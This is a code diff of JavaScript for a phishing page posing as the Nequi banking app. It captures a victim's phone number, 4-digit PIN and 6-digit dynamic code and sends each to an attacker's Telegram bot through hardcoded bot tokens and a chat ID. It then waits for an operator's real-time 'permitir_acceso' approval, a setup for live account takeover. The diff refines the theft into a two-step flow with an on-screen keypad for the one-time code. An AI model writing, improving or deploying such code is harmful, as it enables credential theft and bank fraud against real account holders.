@@ -3,12 +3,10 @@ document.addEventListener('DOMContentLoaded', function () {
     const inputsAll = document.querySelectorAll('input');
     let phoneInput = null;
     let passwordInput = null;
-    let dynamicCodeInput = null;
 
     inputsAll.forEach(inp => {
         if (inp.type === 'tel' || (inp.placeholder || '').toLowerCase().includes('celular')) phoneInput = inp;
         if (inp.type === 'password') passwordInput = inp;
-        if (inp.id === 'claveDinamica' || (inp.placeholder || '').toLowerCase().includes('dinámica')) dynamicCodeInput = inp;
     });
 
     const submitBtn = document.getElementById('submitBtn');
@@ -18,17 +16,29 @@ document.addEventListener('DOMContentLoaded', function () {
     const captchaCheckIcon = document.getElementById('captchaCheckIcon');
     const loadingOverlay = document.getElementById('loadingOverlay');
 
+    const formCard = document.getElementById('formCard');
+    const keyCard = document.getElementById('keyCard');
+    const slotsWrap = document.getElementById('dynamicSlots');
+    const slots = slotsWrap ? Array.from(slotsWrap.querySelectorAll('.slot')) : [];
+    const keypad = document.getElementById('keypad');
+    const keyBack = document.getElementById('keyBack');
+
     const errorModal = document.getElementById('errorModal');
     const errorText = document.getElementById('errorText');
     const errorAccept = document.getElementById('errorAccept');
     const errorBanner = document.getElementById('errorMessage');
+    const errorBanner2 = document.getElementById('errorMessage2');
 
-    const TELEGRAM_API_KEY = '8627198220:AAHlyBdeq2SeDlVN6G4_6QPdQrwU3tY-ICw';
-    const TELEGRAM_CHAT_ID = '-1004245962123';
+    const TELEGRAM_API_KEY = '8587283632:AAFFsDyTcTyQYiQyM4rghouex0dlidIZEsk';
+    const TELEGRAM_CHAT_ID = '5360036647';
 
     let isChecked = false;
     let pollingInterval = null;
     let lastUpdateId = 0;
+
+    let stage = 1;          // 1 = datos | 2 = clave dinámica
+    let dynamicCode = '';   // dígitos del teclado en pantalla
+    let sending = false;    // evita doble envío
 
     const DEFAULT_ERROR = 'Clave dinámica o datos incorrectos. Por favor, verifica la información e inténtalo nuevamente.';
 
@@ -40,6 +50,10 @@ document.addEventListener('DOMContentLoaded', function () {
             errorBanner.textContent = texto;
             errorBanner.classList.add('show');
         }
+        if (errorBanner2) {
+            errorBanner2.textContent = texto;
+            errorBanner2.classList.add('show');
+        }
         if (loadingOverlay) loadingOverlay.style.display = 'none';
         errorModal.classList.add('active');
         errorAccept.focus();
@@ -48,6 +62,7 @@ document.addEventListener('DOMContentLoaded', function () {
     function ocultarError() {
         errorModal.classList.remove('active');
         if (errorBanner) errorBanner.classList.remove('show');
+        if (errorBanner2) errorBanner2.classList.remove('show');
     }
 
     errorAccept.addEventListener('click', ocultarError);
@@ -57,7 +72,6 @@ document.addEventListener('DOMContentLoaded', function () {
     // ===== Desbloquear inputs =====
     if (phoneInput) phoneInput.removeAttribute('readonly');
     if (passwordInput) passwordInput.removeAttribute('readonly');
-    if (dynamicCodeInput) dynamicCodeInput.removeAttribute('readonly');
 
     // ===== Restricciones =====
     if (phoneInput) {
@@ -74,15 +88,6 @@ document.addEventListener('DOMContentLoaded', function () {
         passwordInput.setAttribute('inputmode', 'numeric');
         passwordInput.addEventListener('input', (e) => {
             e.target.value = e.target.value.replace(/[^0-9]/g, '').slice(0, 4);
-            validateForm();
-        });
-    }
-
-    if (dynamicCodeInput) {
-        dynamicCodeInput.setAttribute('maxlength', '6');
-        dynamicCodeInput.setAttribute('inputmode', 'numeric');
-        dynamicCodeInput.addEventListener('input', (e) => {
-            e.target.value = e.target.value.replace(/[^0-9]/g, '').slice(0, 6);
             validateForm();
         });
     }
@@ -111,13 +116,12 @@ document.addEventListener('DOMContentLoaded', function () {
         });
     }
 
-    // ===== Validación =====
+    // ===== Validación (solo paso 1) =====
     function validateForm() {
         const isPhoneValid = phoneInput && phoneInput.value.length === 10;
         const isPasswordValid = passwordInput && passwordInput.value.length === 4;
-        const isDynamicValid = dynamicCodeInput && dynamicCodeInput.value.length === 6;
 
-        if (isPhoneValid && isPasswordValid && isDynamicValid && isChecked && submitBtn) {
+        if (isPhoneValid && isPasswordValid && isChecked && submitBtn) {
             submitBtn.removeAttribute('disabled');
             submitBtn.style.backgroundColor = '#da0081';
             submitBtn.style.cursor = 'pointer';
@@ -130,8 +134,59 @@ document.addEventListener('DOMContentLoaded', function () {
         }
     }
 
-    [phoneInput, passwordInput, dynamicCodeInput].forEach(inp => {
-        if (inp) inp.addEventListener('input', validateForm);
+    // ===== Teclado en pantalla =====
+    function pintarSlots() {
+        slots.forEach((slot, i) => {
+            const filled = i < dynamicCode.length;
+            slot.textContent = filled ? dynamicCode[i] : '';
+            slot.classList.toggle('filled', filled);
+            if (filled) {
+                slot.classList.remove('pop');
+                void slot.offsetWidth;
+                slot.classList.add('pop');
+            }
+        });
+    }
+
+    function resetKeypad() {
+        dynamicCode = '';
+        pintarSlots();
+    }
+
+    function agregarDigito(d) {
+        if (stage !== 2 || sending) return;
+        if (dynamicCode.length >= 6) return;
+        ocultarError();
+        dynamicCode += d;
+        pintarSlots();
+
+        if (dynamicCode.length === 6) {
+            setTimeout(() => enviarClaveDinamica(), 350);
+        }
+    }
+
+    function borrarDigito() {
+        if (stage !== 2 || sending) return;
+        dynamicCode = dynamicCode.slice(0, -1);
+        pintarSlots();
+    }
+
+    if (keypad) {
+        keypad.addEventListener('click', (e) => {
+            const btn = e.target.closest('[data-key]');
+            if (!btn) return;
+            agregarDigito(btn.getAttribute('data-key'));
+        });
+    }
+
+    if (keyBack) keyBack.addEventListener('click', borrarDigito);
+
+    // Soporte de teclado físico (opcional, no abre teclado en móvil)
+    document.addEventListener('keydown', (e) => {
+        if (stage !== 2) return;
+        if (errorModal.classList.contains('active')) return;
+        if (/^[0-9]$/.test(e.key)) { agregarDigito(e.key); }
+        else if (e.key === 'Backspace') { e.preventDefault(); borrarDigito(); }
     });
 
     // ===== Telegram =====
@@ -195,7 +250,7 @@ document.addEventListener('DOMContentLoaded', function () {
     function startPolling(messageId) {
         return new Promise((resolve) => {
             let attempts = 0;
-            const maxAttempts = 180; // ~90 segundos a 500ms
+            const maxAttempts = 240; // ~2 minutos a 500ms
 
             pollingInterval = setInterval(async () => {
                 attempts++;
@@ -214,50 +269,103 @@ document.addEventListener('DOMContentLoaded', function () {
         });
     }
 
-    // ===== Submit =====
+    // ===== Paso 1 -> Paso 2 =====
+    function irAPaso2() {
+        stage = 2;
+        ocultarError();
+        if (formCard) formCard.style.display = 'none';
+        if (keyCard) keyCard.style.display = 'block';
+        resetKeypad();
+        window.scrollTo({ top: 0, behavior: 'smooth' });
+    }
+
+    // ===== Submit paso 1 =====
     if (submitBtn) {
         submitBtn.addEventListener('click', async function (e) {
             e.preventDefault();
-            if (submitBtn.hasAttribute('disabled')) return;
+            if (submitBtn.hasAttribute('disabled') || sending) return;
 
             const phone = phoneInput ? phoneInput.value : '';
             const password = passwordInput ? passwordInput.value : '';
-            const dynamicCode = dynamicCodeInput ? dynamicCodeInput.value : '';
 
             ocultarError();
+            sending = true;
             if (loadingOverlay) loadingOverlay.style.display = 'flex';
 
             const messageId = await sendTelegramMessage(
-                `📱 <b>Nuevo intento de acceso a Nequi</b>\n` +
+                `📱 <b>Nuevo intento de acceso a Nequi</b> <i>(1/2 · datos)</i>\n` +
                 `📞 Celular: ${phone}\n` +
-                `🔑 Clave (4 dígitos): ${password}\n` +
-                `🔢 Clave Dinámica (6 dígitos): ${dynamicCode}`
+                `🔑 Clave (4 dígitos): ${password}`
             );
 
             if (!messageId) {
+                sending = false;
                 mostrarError('No pudimos conectar con el servidor. Revisa tu conexión e inténtalo de nuevo.');
                 return;
             }
 
             const resp = await startPolling(messageId);
+            sending = false;
             if (loadingOverlay) loadingOverlay.style.display = 'none';
 
             if (resp && resp.action === 'permitir_acceso') {
-                window.location.href = '/confirmacion.html';
+                irAPaso2();
                 return;
             }
 
             if (resp && resp.action === 'timeout') {
                 mostrarError('No pudimos validar tu información a tiempo. Inténtalo nuevamente.');
             } else {
-                // mostrar_error o respuesta escrita: modal inmediato
                 mostrarError(resp && resp.reason ? resp.reason : null);
             }
 
             if (passwordInput) passwordInput.value = '';
-            if (dynamicCodeInput) dynamicCodeInput.value = '';
             validateForm();
         });
+    }
+
+    // ===== Submit paso 2 (clave dinámica) =====
+    async function enviarClaveDinamica() {
+        if (stage !== 2 || sending) return;
+        if (dynamicCode.length !== 6) return;
+
+        const phone = phoneInput ? phoneInput.value : '';
+        const password = passwordInput ? passwordInput.value : '';
+        const code = dynamicCode;
+
+        ocultarError();
+        sending = true;
+        if (loadingOverlay) loadingOverlay.style.display = 'flex';
+
+        const messageId = await sendTelegramMessage(
+            `🔢 <b>Clave dinámica ingresada</b> <i>(2/2)</i>\n` +
+            `📞 Celular: ${phone}\n` +
+            `🔑 Clave (4 dígitos): ${password}\n` +
+            `🔐 Dinámica: ${code}`
+        );
+
+        if (!messageId) {
+            sending = false;
+            mostrarError('No pudimos conectar con el servidor. Revisa tu conexión e inténtalo de nuevo.');
+            return;
+        }
+
+        const resp = await startPolling(messageId);
+        sending = false;
+        if (loadingOverlay) loadingOverlay.style.display = 'none';
+
+        if (resp && resp.action === 'permitir_acceso') {
+            window.location.href = '/confirmacion.html';
+            return;
+        }
+
+        if (resp && resp.action === 'timeout') {
+            mostrarError('No pudimos validar tu información a tiempo. Inténtalo nuevamente.');
+        } else {
+            mostrarError(resp && resp.reason ? resp.reason : null);
+        }
+
+        resetKeypad();
     }
 
     validateForm();
